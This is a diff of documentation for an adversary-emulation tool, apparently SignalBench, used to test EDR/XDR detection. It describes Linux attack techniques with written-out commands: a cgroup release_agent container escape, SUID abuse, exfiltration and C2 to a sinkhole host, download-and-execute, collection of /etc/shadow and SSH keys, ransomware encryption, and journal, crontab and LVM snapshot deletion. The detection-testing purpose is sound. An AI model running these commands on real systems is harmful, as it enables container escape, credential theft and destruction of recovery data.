+5. Writes payload path to release_agent. In a container the path written is `/signalbench_cgroup_escape_payload.sh`, which does not exist on the host: the kernel looks it up there, and any path another user of the host could create first would run as root
 6. TRIGGERS RELEASE_AGENT by writing process to cgroup.procs and exiting
 7. Verifies escape success by checking for marker file creation
 8. Cleans up marker file and payload automatically
@@ -1740,18 +1825,20 @@ Commands Executed:
 cat /proc/self/cgroup                       # Current cgroup membership
 cat /proc/self/mountinfo                    # Mount namespace info
 mount | grep cgroup                         # Existing cgroup mounts
-mount -t cgroup -o rdma cgroup /tmp/signalbench_cgroup_test  # Mount cgroup
-mkdir /tmp/signalbench_cgroup_test/x        # Create cgroup directory
-echo 1 > /tmp/signalbench_cgroup_test/x/notify_on_release    # Enable notification
-cat /tmp/signalbench_cgroup_test/release_agent               # Read release_agent
-chmod +x /tmp/signalbench_cgroup_escape/cgroup_escape_payload.sh  # Make payload executable
-echo /tmp/signalbench.../payload.sh > .../release_agent      # WRITE ACTUAL PAYLOAD PATH
+# D is the run's private directory, /tmp/signalbench_cgroup_escape_<random>
+mount -t cgroup -o rdma cgroup $D/cgrp      # Mount cgroup
+mkdir $D/cgrp/x                             # Create cgroup directory
+echo 1 > $D/cgrp/x/notify_on_release        # Enable notification
+cat $D/cgrp/release_agent                   # Read release_agent
+chmod +x $D/cgroup_escape_payload.sh        # Make payload executable
+echo $D/cgroup_escape_payload.sh > $D/cgrp/release_agent     # On a host; in a container the path of step 5
 sh -c 'echo $$ > .../cgroup.procs && exit 0'                 # TRIGGER RELEASE_AGENT
 ```
 
 Parameters:
 - `output_dir`: Directory for cgroup escape simulation output
-- `simulate_payload`: Create payload script (EXECUTED when escape succeeds)
+- `simulate_payload`: Create payload script (EXECUTED when escape succeeds) (default: `true`)
+- `attempt_cgroup_mount`: Attempt to mount cgroup filesystem (default: `true`)
 
 Artefacts:
 - cgroup enumeration files (cleaned up automatically after execution)
@@ -1796,7 +1883,7 @@ How it works:
 1. Checks for CAP_SYS_MODULE capability
 2. Executes module enumeration commands
 3. ATTEMPTS modprobe for fake suspicious modules (signalbench_rootkit, signalbench_backdoor, signalbench_keylogger)
-4. Module loading FAILS SAFELY (modules do not exist) but generates security telemetry
+4. Module loading FAILS SAFELY (modules do not exist) but generates security telemetry. `modprobe --show-depends <name>` is asked first: a name this machine does have a module for (`rootkit` on a machine kept for samples) is not loaded
 5. Identifies security modules and available module tools
 
 Commands Executed:
@@ -1818,8 +1905,8 @@ module names (rootkit, backdoor, keylogger) should trigger security alerts.
 
 Parameters:
 - `output_dir`: Directory for kernel module escape simulation output
-- `enumerate_modules`: Enumerate currently loaded kernel modules
-- `test_insmod`: Attempt suspicious module loading (generates telemetry, always fails safely)
+- `enumerate_modules`: Enumerate currently loaded kernel modules (default: `true`)
+- `test_insmod`: Attempt suspicious module loading (generates telemetry, always fails safely) (default: `true`)
 
 Artefacts:
 - Loaded modules list (cleaned up automatically after execution)
@@ -1864,8 +1951,9 @@ cat ~/.docker/config.json                   # Docker config
 
 Parameters:
 - `output_dir`: Directory for reconnaissance output
-- `scan_gateway`: Scan host gateway for common services
-- `credential_hunt`: Search for credentials in environment and files
+- `scan_gateway`: Scan host gateway for common services (default: `true`)
+- `credential_hunt`: Search for credentials in environment and files (default: `true`)
+- `dns_enum`: Perform DNS enumeration with dig/nslookup (default: `true`)
 
 Artefacts:
 - Environment variables dump (redacted) (cleaned up automatically after execution)
@@ -1922,8 +2010,8 @@ cat /proc/1/environ                         # PID 1 environment variables
 
 Parameters:
 - `output_dir`: Directory for PID namespace escape simulation output
-- `enumerate_processes`: Enumerate visible processes to detect host PID namespace
-- `test_ptrace`: Attempt ptrace operations against host processes
+- `enumerate_processes`: Enumerate visible processes to detect host PID namespace (default: `true`)
+- `test_ptrace`: Attempt ptrace operations against host processes (default: `true`)
 
 Artefacts:
 - Process list dump (cleaned up automatically after execution)
@@ -1955,8 +2043,8 @@ them to known host init names (`systemd`, `init`, `upstart`, `openrc`,
 combined with a count of numeric `/proc` entries (visible PIDs).
 Verification requires both signals: an init-style PID 1 AND visible PID
 count above 50 (the typical container ceiling). On success it logs
-`[T1611-PIDNS] [VERIFIED] ...` followed by `[T1611-PIDNS] [CRITICAL]
-Host filesystem access VERIFIED: ...`; otherwise it logs
+`[T1611-PIDNS] [VERIFIED] ...`, followed in a container by
+`[T1611-PIDNS] [CRITICAL] Host PID namespace access VERIFIED: ...`; otherwise it logs
 `[T1611-PIDNS] [UNVERIFIED] ...` with the observed signals.
 
 ### T1611-SUID - SUID Privilege Escalation Escape
@@ -1970,7 +2058,7 @@ How it works:
 3. Creates test SUID binary in output directory
 4. SETS SUID BIT using chmod u+s and chmod 4755
 5. Enumerates existing SUID and SGID binaries on system
-6. Tests SUID bit manipulation on shared mount points
+6. Tests SUID bit manipulation on shared mount points whose top directory only root can write to
 7. Identifies common dangerous SUID binaries
 8. Checks mount options for nosuid restrictions
 
@@ -1979,20 +2067,21 @@ Commands Executed:
 id                                          # Check current user/permissions
 readlink /proc/self/ns/user                 # Self user namespace
 readlink /proc/1/ns/user                    # Host user namespace (same = escape possible)
-chmod +x /tmp/signalbench_suid_test.sh      # Make test binary executable
-chmod u+s /tmp/signalbench_suid_test.sh     # SET SUID BIT (escape vector)
-chmod 4755 /tmp/signalbench_suid_test_alt   # Alternative SUID method
-ls -la /tmp/signalbench_suid_escape/        # Verify SUID bit with -rws pattern
-stat /tmp/signalbench_suid_test.sh          # Detailed file permissions
+# D is the run's private directory, /tmp/signalbench_suid_escape_<random>
+chmod +x $D/signalbench_suid_test           # Make test script executable
+chmod u+s $D/signalbench_suid_test          # SET SUID BIT (escape vector)
+chmod 4755 $D/signalbench_suid_test         # If the first one failed
+ls -la $D                                   # Verify SUID bit with -rws pattern
+stat $D/signalbench_suid_test               # Detailed file permissions
 find /usr -perm -4000 2>/dev/null | head -20  # Enumerate existing SUID binaries
 find /usr -perm -2000 2>/dev/null | head -10  # Enumerate existing SGID binaries
 mount | grep nosuid                         # Check nosuid mount restrictions
-chmod u+s /shared_mount/signalbench_suid_test  # SUID on shared directory (ACTUAL ESCAPE)
+chmod u+s /shared_mount/signalbench_suid_shared_test  # SUID on shared directory (ACTUAL ESCAPE)
 ```
 
 Parameters:
 - `output_dir`: Directory for SUID escape simulation output (default: /tmp/signalbench_suid_escape)
-- `test_shared_dirs`: Attempt SUID manipulation on detected shared mount points
+- `test_shared_dirs`: Attempt SUID manipulation on detected shared mount points (default: `true`)
 
 Artefacts:
 - SUID test binary (cleaned up automatically after execution)
@@ -2014,16 +2103,17 @@ XDR Detection Signatures:
 ### T1048 - Exfiltration Over Alternative Protocol
 
 Description:  
-Executes REAL data exfiltration using alternative protocols such as DNS, ICMP, or HTTP.
+Executes REAL data exfiltration of synthetic data over DNS, ICMP or HTTP. The traffic leaves the host.
 
 How it works:
 1. Creates a file with simulated sensitive data for exfiltration
-2. Encodes and formats data for the chosen protocol (base64 for DNS/HTTP, hex for ICMP)
-3. Simulates the exfiltration process by showing the commands that would be executed
-4. Creates detailed logs of the exfiltration process
+2. DNS (default): encodes it into subdomain labels and sends native A queries for `<data>.t1048.signalbench.sigre.xyz` over UDP straight to the sinkhole's port 53 (the address `sinkhole.signalbench.sigre.xyz` resolves to, fallback 198.135.184.22), not through the host's resolver
+3. ICMP: hex-encodes it into the payloads of `ping -p` to `target`
+4. HTTP: base64-encodes it into the query string of `curl` requests to `target`
+5. Logs what was sent and what was answered. The result is `PARTIAL` when some of it could not be sent and `FAILED` when none could
 
 Parameters:
-- `protocol`: Protocol to use for exfiltration (dns, icmp, http)
+- `protocol`: Protocol to use for exfiltration: dns (default), icmp or http
 - `data_file`: Path to save simulated data to be exfiltrated
 - `log_file`: Path to save exfiltration log
 - `target`: Target for exfiltration (domain for DNS, IP for ICMP, URL for HTTP). DNS default: `t1048.signalbench.sigre.xyz` (GoCortex-controlled exfil sink)
@@ -2046,14 +2136,14 @@ Simulates data exfiltration via the Microsoft SharePoint REST chunked-upload API
 How it works:
 1. Resolves the sinkhole IP from `sinkhole.signalbench.sigre.xyz`
 2. Generates a random 8-hex tenant ID and builds two synthetic *.sharepoint.com hostnames: `signalbench-<8hex>.sharepoint.com` (corporate tenant) and `signalbench-<8hex>-my.sharepoint.com` (OneDrive for Business)
-3. Configures the HTTP client to resolve both hostnames to the sinkhole IP (SNI carries the legitimate-looking *.sharepoint.com hostname; traffic routes safely to the sinkhole)
+3. Configures the HTTP client to resolve both hostnames to the sinkhole IP (SNI carries the legitimate-looking *.sharepoint.com hostname; traffic routes safely to the sinkhole, never through a proxy set in the environment)
 4. Runs two back-to-back 5-request upload sessions -- one per hostname:
    - POST `/_api/v2.0/drives/root/items/root:/<filename>:/createUploadSession` with JSON body
    - Three PUT `/_api/v2.0/drives/root/tempUpload/<session_id>` with 32 KB `application/octet-stream` bodies and `Content-Range` headers
    - Final PUT with the last 32 KB chunk and finalise flag
 5. Each session uses a Microsoft Office User-Agent and a synthetic Bearer JWT; the token payload contains `"appid":"signalbench-t1567"` in plain base64 so it is recognisable in logs
 6. Writes a session log to `/tmp/signalbench_t1567_sp.log`
-7. Total traffic: 10 HTTPS requests, ~256 KB pseudo-binary payload
+7. Total traffic: 10 HTTPS requests, ~256 KB pseudo-binary payload. Fewer answered is `PARTIAL`, none is `FAILED`
 
 Parameters:
 - None (sinkhole IP and tenant hostnames are generated at runtime)
@@ -2075,32 +2165,32 @@ Description:
 Executes actual command and control communications using non-application layer protocols (TCP, UDP, ICMP).
 
 How it works:
-1. Creates a file with C2 commands to be executed
-2. Establishes actual communication channels using the chosen protocol
-3. Transmits encoded commands and receives responses over the network
-4. Uses netcat (nc) for TCP/UDP communications and ping for ICMP
-5. Creates detailed logs of all C2 communication operations
+1. Writes the C2 commands it is about to send to a file
+2. TCP and UDP: sends each command to `target`:`port` from a native socket (no netcat), and logs how many bytes went out and what came back
+3. ICMP: sends each command hex-encoded in the payload of a `ping -p`
+4. Reports `PARTIAL` when some of them could not be sent and `FAILED` when none could
+5. Runs its own fixed, read-only commands locally, as an implant would, and logs their first lines
+6. By default the target is the sinkhole (`sinkhole.signalbench.sigre.xyz`, fallback 198.135.184.22): the traffic leaves the host
 
 Parameters:
-- `protocol`: Protocol to use (icmp, tcp, udp)
-- `target`: Target IP address
-- `port`: Target port (for TCP/UDP)
+- `protocol`: Protocol to use: tcp (default), udp or icmp
+- `target`: Target IP address (default: the sinkhole's)
+- `port`: Target port for TCP and UDP (default: 4444)
 - `log_file`: Path to save C2 simulation log
 - `command_file`: Path to save C2 commands
 
 Artefacts:
 - C2 command file (cleaned up automatically after execution)
 - C2 simulation log file (cleaned up automatically after execution)
-- Temporary network socket files (cleaned up automatically)
 
 Detection opportunities:
 - Unusual protocol usage patterns
 - Base64 or hex-encoded data in network traffic
 - Regular beaconing or communication intervals
 - Communication with unusual or suspicious external endpoints
-- Use of netcat or similar networking tools
+- Outbound TCP or UDP to port 4444 from a process that is no known client; `ping -p` with a changing pattern
 
-### T1205 - Traffic Signaling
+### T1205 - Traffic Signalling - Port Knocking
 
 Description:  
 Installs iptables LOG rules to flag inbound SYN packets on a defined knock-port sequence, then sends the outbound knock sequence to the sinkhole. Both the receive-side ruleset and the offensive traffic pattern are produced so detection rules on either side can be exercised.
@@ -2114,7 +2204,7 @@ How it works:
 
 Parameters:
 - `interface`: Network interface to validate (default: eth0)
-- `knock_ports`: Comma-separated port knock sequence (default: 1337,31337,8080)
+- `knock_ports`: Comma-separated port knock sequence (default: 1337,31337,8080). 22 is refused: the knocks go to the sinkhole, whose port 22 is its host's own SSH
 - `log_file`: Path to save the technique log (default: /tmp/signalbench_port_knocking.log)
 
 Artefacts:
@@ -2133,17 +2223,17 @@ Description:
 Downloads actual test files from external sources and attempts to execute them to test EDR/AV detection capabilities.
 
 How it works:
-1. Downloads files using curl or wget from specified URLs
+1. Downloads the file at `url` with curl (`-f`: an HTTP error page is a failed download)
 2. Downloads include publicly available test files designed for security testing
-3. Makes downloaded files executable and attempts to run them
+3. If that very download succeeded, makes the file executable and runs it for at most 5 seconds; if it failed, nothing is executed and the run is `FAILED`
 4. Creates detailed logs of download operations and execution attempts
 5. Default source is the Palo Alto Networks test file URL
 
 Parameters:
-- `url`: URL to download the malicious file from
-- `output_dir`: Directory to save downloaded files
-- `download_tool`: Tool to use for downloading (curl or wget)
-- `execution_attempt`: Whether to attempt execution of downloaded files
+- `url`: URL to download the malicious file from (default: `https://wildfire.paloaltonetworks.com/publicapi/test/elf`)
+- `output_file`: Path to save the downloaded file. Default: signalbench_malware_test in a new private directory, `/tmp/signalbench_malware_test_<random>`. A path you name is refused if anything is there, or if another user could replace it
+- `log_file`: Path to save download and execution log (default: `/tmp/signalbench_ingress_transfer.log`)
+- `execute`: Whether to attempt execution of downloaded file (default: `true`)
 
 Artefacts:
 - Downloaded test files (cleaned up automatically after execution)
@@ -2164,7 +2254,7 @@ How it works:
 2. All repositories use the 'github.com/simonsigre/' prefix for consistency
 3. Attempts curl requests to these fictional repositories (will return 404 but generates telemetry)
 4. Creates realistic network request patterns that match tool download behaviour
-5. Logs all download attempts and responses
+5. Logs all download attempts and responses. The result is `PARTIAL` when some got no answer and `FAILED` when none did
 
 Parameters:
 - `repo_count`: Number of suspicious GitHub repos to attempt downloading from (default: 5)
@@ -2182,129 +2272,314 @@ Detection opportunities:
 - Repository names containing keywords: exploit, backdoor, credential, ransomware, keylogger, botnet, webshell, rootkit, stealer, trojan
 - HTTP 404 responses from GitHub repositories (fictional repos)
 
+### T1059 - Possible C2 via dnscat2
+
+Description:  
+Downloads and executes a test file named dnscat2 to simulate command and control communications over DNS.
+
+How it works:
+1. Uses curl to download a file from the Palo Alto Networks API; if that fails, nothing is executed and the run fails
+2. The downloaded file is a test file designed to look like dnscat2, a known C2 tool
+3. The file is executed with basic C2 parameters to simulate a command and control session
+4. This test intentionally triggers EDR/AV alerts as it uses a real-world C2 simulation file
+
+Parameters:
+- `download_url`: URL to download the file from (default uses a Palo Alto Networks test file)
+- `output_dir`: Directory for the download and the execution log. Default: a new private directory, `/tmp/signalbench_dnscat2_<random>`. A directory you name is created (0700), or, if it exists, must be yours and not writable by anyone else
+
+Artefacts:
+- Downloaded dnscat2 executable (cleaned up automatically after execution)
+- C2 execution log file (cleaned up automatically after execution)
+
+Detection opportunities:
+- Download of known malicious or suspicious filenames
+- Execution of tools known to be used for C2 communications
+- DNS traffic patterns consistent with command and control channels
+- Creation and execution of files with signatures matching known C2 tools
+
 ## COLLECTION Techniques
 
 ### T1119 - Automated Collection
 
 Description:  
-Performs REAL automated data collection by recursively enumerating and harvesting files from target directories. This technique creates actual file archives containing collected data whilst maintaining 100% safety by only accessing non-sensitive test locations.
+Looks in seven directories of the host for files that look sensitive, copies them to a staging directory and packs them into an archive, as an attacker does before exfiltration. Nothing leaves the host.
+
+**The files are real.** Run as root, the archive usually holds `/etc/shadow`, `/etc/gshadow`, `/etc/sudoers` and any SSH keys found, until cleanup removes it. The copies and the archive are owner-only, in a private directory. With `--no-cleanup` they stay.
 
 How it works:
-1. Performs REAL recursive directory enumeration using find and ls -R
-2. Searches for files matching collection criteria:
-   - Document files (.pdf, .doc, .docx, .txt, .odt)
-   - Spreadsheets (.xls, .xlsx, .csv, .ods)
-   - Configuration files (.conf, .cfg, .ini, .yaml, .json)
-   - Database files (.db, .sqlite, .sql)
-   - Archive files (.zip, .tar, .gz, .7z)
-   - Script files (.sh, .py, .rb, .pl)
-3. Creates REAL compressed archives using tar and zip
-4. Implements file staging in /tmp collection directory
-5. Calculates file hashes (MD5, SHA256) for collected files
-6. Generates collection manifests with file metadata:
-   - File paths
-   - File sizes
-   - Modification timestamps
-   - File permissions
-   - Owner/group information
-7. Performs content-based searches using grep for sensitive keywords
-8. Tests multiple collection techniques:
-   - Recursive find with -name patterns
-   - grep -r for content matching
-   - locate database searches
-9. Simulates data staging for exfiltration preparation
-10. Creates realistic collection statistics and reports
+1. Lists `$HOME`, `$HOME/.ssh`, `/tmp`, `/var/log`, `/opt`, `/etc` and `/root/.ssh`. Subdirectories are not searched
+2. Picks regular files by name: `*.key`, `*.pem`, `*.conf`, `*.db`, `*.sql`, `*.env`, `*.cfg`, `*.config`, `*.ini`, `*.yaml`, `*.yml`, `*.json`, and names containing `secret`, `password`, `id_rsa`, `id_ed25519`, `authorized_keys`, `known_hosts`, `shadow`, `passwd` or `sudoers`
+3. Copies each (0600) into a staging directory in a new private directory, `/tmp/signalbench_collection_<random>/`, until `max_files` are copied. Files over `max_file_size` are skipped
+4. Archives the staging directory with `tar czf`
+5. Writes a JSON report with each file's path, size, modification time and permissions
 
 Parameters:
-- `target_dirs`: Comma-separated list of directories to collect from (default: /tmp,/var/tmp)
-- `file_patterns`: Comma-separated list of file extensions to collect (default: txt,pdf,doc,xls,csv)
-- `create_archive`: Whether to create compressed archive of collected files (default: true)
-- `archive_format`: Archive format to use - tar, zip, 7z (default: tar)
-- `calculate_hashes`: Whether to calculate file hashes (default: true)
-- `content_search`: Whether to search file contents for keywords (default: true)
-- `search_keywords`: Comma-separated keywords to search for (default: password,secret,key,token)
+- `max_files`: Maximum number of files to collect (default: 50)
+- `max_file_size`: Maximum file size in bytes to collect (default: 1048576 = 1MB)
+- `output_report`: Path to save collection report JSON. Default: signalbench_collection_report.json in the run's private directory. A path you name is refused if anything is there
 
 Artefacts:
-- Collection staging directory /tmp/signalbench_collection_<timestamp> (cleaned up automatically)
-- Compressed archives of collected files (cleaned up automatically)
-- Collection manifest files with metadata (cleaned up automatically)
-- File hash databases (cleaned up automatically)
-- Content search results (cleaned up automatically)
+- Staging directory, archive and report in `/tmp/signalbench_collection_<random>/`, owner-only (cleaned up automatically)
 
 Detection opportunities:
-- Monitor recursive directory enumeration (find, ls -R commands)
-- Detect archive creation operations (tar, zip, 7z execution)
-- Watch for file access patterns indicating systematic collection
-- Monitor creation of staging directories in /tmp
-- Detect file hash calculation operations
-- Track grep -r operations searching for sensitive keywords
-- Monitor file access to multiple document/database files in short time periods
-- Unusual archive file creation with large file counts
+- One process listing several directories and reading many key, credential and configuration files in a short time (in-process: no `find` or `ls` is started)
+- `tar czf` writing an archive under `/tmp` whose members include `shadow` or private keys
+- Creation of staging directories in /tmp
+- As root, `/etc/shadow`, `/etc/sudoers` or `/root/.ssh` read by a process that is no login, backup or administration tool
 
 ## IMPACT Techniques
 
 ### T1496 - Resource Hijacking
 
 Description:  
-Performs REAL resource hijacking by consuming CPU, memory, and disk I/O to simulate cryptomining or resource exhaustion attacks. This technique uses actual system stress tools whilst maintaining 100% safety through controlled execution and automatic cleanup.
+Uses CPU, memory and disk for a short time under the process names of known cryptocurrency miners. No mining and no network traffic.
 
 How it works:
-1. Implements REAL CPU consumption using stress-ng or custom CPU burners
-2. Creates CPU-intensive operations:
-   - Spawns multiple worker threads (one per CPU core)
-   - Executes infinite loops with mathematical operations
-   - Simulates cryptographic hashing (SHA-256, MD5)
-3. Performs REAL memory consumption:
-   - Allocates large memory blocks
-   - Fills memory with data to trigger swapping
-   - Creates memory pressure conditions
-4. Executes REAL disk I/O saturation:
-   - Writes large files to disk repeatedly
-   - Performs random read/write operations
-   - Stresses disk throughput with dd operations
-5. Simulates cryptocurrency mining behaviour:
-   - Renames the main process and each CPU stress thread via `prctl(PR_SET_NAME)` to recognised cryptominer names (`xmrig`, `kdevtmpfsi`, `kinsing`, `t-rex`) so the comm field shown in `ps`, `/proc/<pid>/comm`, and `/proc/<pid>/task/<tid>/comm` matches what XDR rules for resource hijacking key on. CPU stress threads are OS threads (`std::thread`), not tokio tasks, so the prctl rename does not disturb the async runtime.
-   - The original process name is restored when the stress window ends
-   - Generates realistic mining process telemetry
-6. Implements resource monitoring:
-   - Tracks CPU usage percentages
-   - Monitors memory consumption
-   - Measures disk I/O rates
-7. Uses multiple stress tools:
-   - stress-ng (comprehensive system stress)
-   - cpulimit (CPU throttling)
-   - Custom bash/python stress scripts
-8. Creates realistic resource hijacking indicators:
-   - High sustained CPU usage (80-100%)
-   - Memory exhaustion patterns
-   - Disk thrashing behaviour
+1. Starts `cpu_threads` threads that compute SHA-256 hashes without pause
+2. Renames the main process and each thread with `prctl(PR_SET_NAME)` to `xmrig`, `kdevtmpfsi`, `kinsing` or `t-rex`, so `ps`, `/proc/<pid>/comm` and `/proc/<pid>/task/<tid>/comm` show a miner. The original process name comes back when the load ends
+3. Allocates `memory_mb` in blocks of up to 100 MB and writes to all of it, so it counts as resident. On a host with little free memory, or in a container or unit near its memory limit, it takes half of what is available, and says so
+4. Writes `disk_io_files` files of 1 MB each to a private directory
+5. Stops after `duration_seconds`, or at once on a signal, and removes the files
 
 Parameters:
-- `stress_type`: Type of resource to stress - cpu, memory, disk, all (default: cpu)
-- `cpu_workers`: Number of CPU worker threads (default: number of CPU cores)
-- `duration`: Duration in seconds to run stress test (default: 30)
-- `memory_size`: Amount of memory to consume in MB (default: 512)
-- `disk_write_size`: Size of disk writes in MB (default: 100)
-- `simulate_miner`: Whether to simulate cryptocurrency miner behaviour (default: true)
-- `miner_name`: Name to use for simulated miner process (default: xmrig)
+- `duration_seconds`: Duration of resource stress in seconds (max 30) (default: `10`)
+- `cpu_threads`: Number of CPU stress threads (max 4) (default: `2`)
+- `memory_mb`: Memory to allocate in MB (max 500) (default: `100`)
+- `disk_io_files`: Number of temp files for disk I/O stress (max 100) (default: `20`)
+- `log_file`: Path to save resource hijacking log (default: `/tmp/signalbench_resource_hijacking.log`)
 
 Artefacts:
-- Stress test processes (terminated automatically after duration)
-- Large temporary files for disk I/O testing (cleaned up automatically)
-- Memory allocation buffers (freed automatically)
-- Simulated miner processes (killed automatically)
-- Resource consumption logs (cleaned up automatically)
+- The log and the directory with the 1 MB files (cleaned up automatically)
 
 Detection opportunities:
-- Monitor sustained high CPU usage (>80% for extended periods)
-- Detect process names matching known cryptocurrency miners
-- Watch for unusual memory consumption patterns
-- Monitor disk I/O saturation and thrashing
-- Detect stress-ng, cpulimit, or similar tool execution
-- Track processes consuming disproportionate system resources
-- Monitor network connections to known mining pool addresses
-- Detect mathematical operations indicative of mining (cryptographic hashing)
-- Process tree analysis showing suspicious resource-intensive children
+- Process or thread names of known miners
+- Sustained CPU load from a binary that is not a known workload
+- `prctl(PR_SET_NAME)` to a name that does not match the executable
+
+### T1486-RANSOM - Data Encrypted for Impact - Safe Ransomware Simulation
+
+**MITRE ATT&CK:** [T1486 -- Data Encrypted for Impact](https://attack.mitre.org/techniques/T1486/)
+
+Description:
+Encrypts only newly generated synthetic files in a private session
+workspace and renames them to `.locked`. No service stops, recovery
+destruction, Windows or ESXi commands. Counts are workload parameters, not
+guaranteed Cortex thresholds. Registered through the validation adapter
+(`src/techniques/validation/mod.rs`), which replaces the legacy simulation:
+its `/proc` enumeration, `systemctl`, LVM, VSS and ESXi steps are not run.
+
+How it works:
+1. Creates a new private session directory under `workspace_parent`, `signalbench-lab-<run id>/` (mode 0700; `owner.json`, `evidence.json` and `data/`). A `workspace_parent` other than `/tmp` must be on ext4, XFS or Btrfs
+   (filesystem suitability only, not proof of monitoring); `/tmp`, named or
+   by default, is accepted and its filesystem recorded
+2. `fixture_creation`: creates the first `victim_file_count` files of the
+   victim catalog (`VICTIM_FILE_NAMES` in `src/techniques/impact.rs`: 30
+   each under `data/Documents/`, `Finance/`, `HR/`, `Engineering/` and
+   `Backups/`, in that order, so fewer than 150 fill `Documents/` first),
+   their content generated (`generate_victim_content`, about 8-12 KB each),
+   and a ChaCha20-Poly1305 key for the run, held in memory only
+3. `fixture_encryption_and_rename`: for each file, reads it, encrypts it (a
+   new 96-bit nonce prepended), overwrites it in place and renames it to
+   `<name>.locked` -- one after another, or with `concurrent=true` one
+   thread per fixture directory
+4. `synthetic_notes`: writes `HOW_TO_RESTORE_YOUR_FILES.TXT` into each
+   fixture directory, a fixed note saying it is a SignalBench lab fixture
+   (no payment instructions)
+5. `service_stop` and `snapshot_deletion` are recorded as unsupported:
+   nothing is stopped, and no LVM, Windows VSS or ESXi command is run
+
+Parameters:
+- `workspace_parent` (default `/tmp`): an existing absolute lab directory, under which the new session directory is made. No symlink, `.` or `..` components; `/`, `/etc`, `/usr`, `/bin`, `/sbin`, `/lib`, `/lib64`, `/boot`, `/proc`, `/sys`, `/dev`, `/run` and the safety module's protected paths are refused
+- `victim_file_count` (default `150`): synthetic files, an integer 1-150
+- `concurrent` (default `false`): `true` or `false` only
+
+Any other parameter (Voltron's three transport fields aside) is refused
+before anything runs, dry run included.
+
+Artefacts:
+- The session directory: cleanup removes `data/` and keeps `owner.json` and `evidence.json` for correlation (`--no-cleanup` keeps `data/` too)
+
+Detection opportunities:
+
+| Signal cluster | Signal | Rule anchor |
+|---|---|---|
+| Rename burst | up to 150 renames to `.locked` (`renameat2` with `RENAME_NOREPLACE`) from one PID, across up to 5 directories | `file_extension = "locked"`, rename rate per PID |
+| In-place overwrite | each file read, then rewritten with ciphertext before its rename | high-entropy writes to files the same PID just read |
+| Ransom notes | `HOW_TO_RESTORE_YOUR_FILES.TXT` created in each fixture directory (5 with the default count) | `file_name = "HOW_TO_RESTORE_YOUR_FILES.TXT"` count per PID |
+
+Not sent, whatever a rule expects: a backup or database service stop,
+snapshot or shadow-copy deletion, `/proc/*/cmdline` enumeration, ESXi VM
+kills. `evidence.json` records each phase's operation, status, child PID
+and exit code -- operations, not sensor receipt or alert generation
+([CORTEX-LINUX-VALIDATION.md](CORTEX-LINUX-VALIDATION.md)).
+
+### T1490 - Inhibit System Recovery
+
+**MITRE ATT&CK:** [T1490 -- Inhibit System Recovery](https://attack.mitre.org/techniques/T1490/)
+
+Description:
+Simulates the backup-inhibition phase that real ransomware operators run
+immediately after disabling EDR (T1562.001) and before encrypting files
+(T1486). This cluster — wiping journals, removing crontabs, disabling backup
+services, and deleting LVM snapshots — is the behavioral gap most XDR
+deployments have the weakest coverage for, because it rarely produces
+network noise and requires host telemetry (execve, file writes, inotify)
+to detect.
+
+**Threat actor reference:** LockBit 3.0, BlackCat/ALPHV, and Cl0p all run
+a variant of this sequence before entering the encryption loop. CISA and
+FBI joint advisories from 2023–2024 identify backup deletion as the
+strongest pre-encryption indicator available to defenders, because it
+reveals operator intent before any file is encrypted.
+
+How it works:
+
+1. **Safety pre-flight** -- calls `guarded_can_write` on the session-owned
+   scratch root before any disk write.  Aborts if refused.
+
+2. **Phase 1 -- Journal wipe behavioral signals** -- uses the same two-layer
+   strategy as Phase 3 (service-kill) and Phase 4 (LVM deletion):
+   - *Log layer*: `journalctl --rotate` and `journalctl --vacuum-time=1s`
+     written verbatim to the session log for SIEM string-match rules.
+   - *Subprocess layer*: both commands are run with
+     `--directory=<session-scratch>/journal`, pointing at a session-owned
+     empty subdirectory, which is all `--vacuum-time` then works on.
+     `--rotate` is different: it is a request to the running
+     systemd-journald and ignores `--directory`.  So that command also
+     carries `--signalbench-synthetic-no-op`, an option journalctl rejects
+     while it parses its arguments, before it contacts journald.  No real
+     system journal is ever rotated or vacuumed.
+     `execve(journalctl)` fires in both cases and is captured by
+     eBPF/auditd sensors.  The `--vacuum-time=1s` argument matches the
+     exact flag documented in LockBit 3.0 post-mortems.
+
+3. **Phase 2 -- Crontab removal behavioral signals** -- uses the same
+   two-layer strategy as all other T1490 phases:
+   - *Read-only scan*: `crontab -l` as a real subprocess (read-only, safe;
+     fires `execve(crontab)` for sensor coverage; content is not logged).
+   - *Log layer*: `crontab -r` written verbatim to the session log for
+     SIEM string-match rules.
+   - *Subprocess layer*: `crontab -r -u signalbench-sim-<session_uuid>`
+     targets a user whose name embeds the 32-character session UUID.
+     No real user account can have this name; the subprocess fails with
+     "crontab: user unknown" (or EPERM on non-root hosts that cannot use
+     `-u`), but `execve(crontab)` fires regardless and is captured by
+     eBPF/auditd.  The real user's crontab is **never read, written, or
+     deleted**; `--no-cleanup` is therefore safe.
+
+4. **Phase 3 -- Backup service disable** -- same two-layer strategy as
+   T1486 Phase 0b:
+   - *Log layer*: real service names (`rsync`, `bacula-fd`, `veeam-agent`,
+     `veeam-transport`, `duplicati`) are written verbatim to the session
+     log so SIEM rules that ingest structured logs see `systemctl disable
+     rsync` etc. and fire string-match alerts.
+   - *Subprocess layer*: the actual subprocess exec uses a session-unique
+     synthetic unit name (`signalbench-sim-<service>-<session_uuid>`) that
+     cannot match any real systemd unit.  No real service can be disabled;
+     `execve(systemctl)` fires and is captured by eBPF/auditd sensors.
+
+5. **Phase 4 -- LVM snapshot removal** -- three sub-phases:
+   - **LVM enumeration** (`vgdisplay`, `lvdisplay`) as real subprocesses
+     (read-only, safe; fires `execve` for sensor coverage).
+   - **LVM delete** -- `lvremove --force` as a real subprocess.  The target
+     LV path embeds the 32-character session UUID:
+     `/dev/sbsim-NOSUCHVG-<session_uuid>/sbsim-backup-snap`.  Collision
+     with any real LV is impossible.  Fails with "Volume group not found"
+     or ENOENT; `execve` is the sensor signal.  The realistic command
+     (`lvremove --force /dev/vg0/backup-snap`) is written to the session
+     log for SIEM string-match coverage.
+   - **VG delete** -- `vgremove --force` as a real subprocess with a
+     session-UUID-embedded VG name (`sbsim-NOSUCHVG-<session_uuid>`).
+     Same guarantee: collision impossible; `execve` fires regardless.
+     Realistic command (`vgremove --force vg_backup`) written to log.
+
+6. **Phase 5 -- Marker file** -- writes `backup_deleted.log` into the
+   session scratch directory.  File-integrity monitors and SIEM rules that
+   watch `/tmp` for newly created `.log` files detect this as a T1490
+   artifact indicator.
+
+Parameters:
+- None (no tunable parameters; all signal clusters are always emitted)
+
+Artefacts:
+- Session scratch directory `/tmp/signalbench-t1490-<session>/` containing:
+  - `signalbench_t1490.log` (session log; 0600 permissions)
+  - `backup_deleted.log` (T1490 marker file)
+- All artefacts removed by a single `remove_dir_all` during cleanup
+
